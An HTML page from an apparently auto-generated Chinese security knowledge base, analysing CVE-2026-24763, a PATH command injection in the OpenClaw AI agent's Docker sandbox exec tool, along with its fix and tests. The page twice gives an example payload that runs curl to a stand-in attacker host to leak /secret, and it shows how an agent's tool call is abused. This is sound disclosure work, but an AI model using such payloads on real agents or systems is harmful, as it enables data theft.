@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-24763：OpenClaw 命令注入漏洞分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-24763：OpenClaw 命令注入漏洞分析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：CVE-2026-24763：OpenClaw命令注入漏洞分析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-02-03
+ · 作者：fastcoll111 · <a href="https://xz.aliyun.com/news/91393" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+OpenClaw（原名 Clawdbot）是一款部署在用户设备上的个人 AI 助手/Agent，具备通过 bash 工具在 Docker 沙箱内执行命令的能力。CVE-2026-24763 是其 Docker 沙箱执行机制中的命令注入漏洞（GHSA-mc68-q9jw-2h3v），根因是 AI Agent 在构建 shell 命令时对用户可控的 PATH 环境变量处理不安全，导致已认证且能控制环境变量的用户可在容器内实现任意命令执行。该漏洞属于典型的 AI Agent 工具执行链（tool execution path）安全问题。
+
+【时间线】
+- 2026.1.29 之前版本：漏洞存在于 src/agents/bash-tools.shared.ts 的 Docker exec 命令构建逻辑中；
+- 2026.1.29 版本：官方发布修复（commit 771f23d），通过 Docker -e 机制传递 PATH 并新增回归测试；
+- 2026-02-03：漏洞分析文章公开披露。
+
+【攻击原理】
+漏洞核心在于字符串拼接构造 shell 命令而非参数化传递环境变量。代码使用模板字符串将 params.env.PATH 直接嵌入最终传给 sh -lc 的命令参数：
+export PATH=&#34;${params.env.PATH}:$PATH&#34;; command
+由于 sh -lc 会完整解析整个命令字符串（包括双引号内的内容），若 PATH 值中包含 $(...)、反引号、; 等 shell 元字符，这些载荷会在 export 语句执行前的 shell 解析阶段被展开并执行，从而绕过预期语义实现命令注入。
+
+【攻击详情】
+攻击流程为：已认证用户调用 Clawdbot 的 exec 工具，指定 host=sandbox，并传入恶意环境变量，例如：
+{&#34;command&#34;: &#34;ls&#34;, &#34;env&#34;: {&#34;PATH&#34;: &#34;$(curl attacker.com?leak=$(cat /secret))&#34;}}
+后端 buildDockerExecArgs 函数将恶意 PATH 直接插值，形成 sh -lc &#39;export PATH=&#34;$(curl ...):$PATH&#34;; ls&#39;；docker exec 在容器内启动 sh -lc 后，shell 在解析阶段先执行 $(curl ...) 命令替换，导致任意命令运行（示例中为读取 /secret 并外泄至攻击者服务器）。
+
+【修复方案分析】
+修复采用环境变量参数化传递：不再将 PATH 拼入 shell 命令字符串，而是通过 Docker 的 -e 机制以内部专用变量名传递（CLAWDBOT_PREPEND_PATH=...），命令字符串仅保留原始命令；容器内预置的 login shell 启动脚本在 shell 内部安全拼接 PATH。由于该值经 Docker -e 机制设置，不会被二次解析为 shell 代码——即使包含 $(...) 也仅作为普通字符串存储，不触发命令替换。新增测试明确验证两点：PATH 被转存至 CLAWDBOT_PREPEND_PATH，且最终 sh -lc 命令字符串中不包含原始 PATH 值，从而阻断注入链。
+
+【攻击特征】
+- 攻击前提：需已认证且能控制环境变量，属于授权后攻击面；
+- 攻击入口：AI Agent 的工具调用接口（exec 工具 + Docker 沙箱模式）；
+- 注入点：环境变量 PATH 中的 shell 元字符（命令替换 $(...)、反引号、分号等）；
+- 利用效果：容器内任意命令执行，可窃取容器内敏感数据，影响范围受沙箱边界约束；
+- 根因特征：典型的 shell 命令字符串拼接缺陷，修复思路体现了 AI Agent 沙箱执行环境中&#39;数据与代码分离&#39;的安全设计原则，对其他具备命令执行能力的 AI Agent 产品具有普遍参考价值。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:16:07</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>CVE-2026-24763：OpenClaw命令注入漏洞分析</p>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞来源
+漏洞描述
+OpenClaw（原名 Clawdbot）是一款运行在用户设备上的个人 AI 助手。在 2026.1.29 版本之前，OpenClaw 的 Docker 沙箱执行机制存在命令注入漏洞，原因是其在构建 shell 命令时对 PATH 环境变量的处理不安全。已认证且能够控制环境变量的用户可以影响容器内命令的执行。此漏洞已在 2026.1.29 版本中修复。
+漏洞原理
+Clawdbot 在 Docker 沙箱模式下构造容器内执行命令时，将用户可控的 PATH 环境变量未经转义直接拼接到 shell 命令字符串中（如
+export PATH=&#34; $ {user_input}: $ PATH&#34;; command
+），由于该字符串会被容器内的
+sh -lc
+解析执行，攻击者可通过在 PATH 中注入如
+$ (...)
+等 shell 元字符，使恶意代码在 shell 解析阶段被提前执行，从而实现任意命令注入。
+漏洞分析
+该漏洞存在于代码文件：
+src/agents/bash-tools.shared.ts
+const pathExport = params.env.PATH ? `export PATH=&#34;${params.env.PATH}:$PATH&#34;; ` : &#34;&#34;;
+  args.push(params.containerName, &#34;sh&#34;, &#34;-lc&#34;, `${pathExport}${params.command}`);
+此处使用模板字符串将
+params.env.PATH
+直接嵌入到最终传递给
+sh -lc
+的命令参数中。
+由于
+sh -lc
+会完整解析整个命令字符串（包括双引号内的内容），若
+params.env.PATH
+包含如
+$ (...)
+、反引号、
+;
+等 shell 元字符，这些内容会在
+export
+执行前被 shell 展开并执行
+漏洞流程
+用户发起请求
+已认证用户调用 Clawdbot 的 exec 工具，指定
+host=sandbox
+，并传入自定义环境变量：
+{
+  &#34;command&#34;: &#34;ls&#34;,
+  &#34;env&#34;: {
+    &#34;PATH&#34;: &#34;$(curl attacker.com?leak=$(cat /secret))&#34;
+  }
+}
+后端将请求参数传递给
+src/agents/bash-tools.shared.ts
+中的
+buildDockerExecArgs
+函数将恶意
+PATH
+直接插值到 shell 命令中：
+sh -lc &#39;export PATH=&#34;$(curl ...):$PATH&#34;; ls&#39;
+docker exec
+在容器内启动
+sh -lc
+，传入上述字符串。
+容器内的 shell 在解析命令时，先执行
+$ (curl ...)
+，导致任意命令运行。
+漏洞修复
+不再将
+PATH
+拼入 shell 命令字符串
+若存在
+params.env.PATH
+，则将其值通过
+-e
+传递给容器，但
+使用一个内部专用环境变量名
+：
+ts
+if (params.env.PATH) {
+  args.push(&#34;-e&#34;, `CLAWDBOT_PREPEND_PATH=${params.env.PATH}`);
+}
+shell 命令字符串中
+不再出现任何
+PATH
+相关内容
+，仅保留原始命令：
+ts
+args.push(params.containerName, &#34;sh&#34;, &#34;-lc&#34;, params.command);
+依赖容器内预置的 shell 配置处理 PATH
+if [ -n &#34;$CLAWDBOT_PREPEND_PATH&#34; ]; then
+  export PATH=&#34;$CLAWDBOT_PREPEND_PATH:$PATH&#34;
+fi
+该脚本在 login shell（
+sh -l
+）启动时自动执行，在 shell 内部安全地拼接 PATH，而非由外部传入拼接好的命令字符串。
+由于
+$ CLAWDBOT_PREPEND_PATH
+的值是通过 Docker 的
+-e
+机制设置的环境变量，其内容不会被二次解析为 shell 代码——即使包含
+$ (...)
+，也仅作为普通字符串存储，不会触发命令替换。
+在
+src/agents/bash-tools.test.ts
+中新增的测试明确验证了两点：
+PATH 被转存到
+CLAWDBOT_PREPEND_PATH
+：
+expect(args).toContain(`CLAWDBOT_PREPEND_PATH=${injectedPath}`);
+最终传给
+sh -lc
+的命令字符串中不包含原始 PATH 值：
+expect(commandArg).not.toContain(injectedPath);
+这表明：攻击载荷（如
+$ (...)
+）仅作为环境变量值传递，未进入可被 shell 解析的命令上下文，从而阻断注入链。
+参考
+github.com：https://github.com/openclaw/openclaw/security/advisories/GHSA-mc68-q9jw-2h3v
+github.com：https://github.com/openclaw/openclaw/commit/771f23d36b95ec2204cc9a0054045f5d8439ea75
+github.com：https://github.com/openclaw/openclaw/releases/tag/v2026.1.29</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
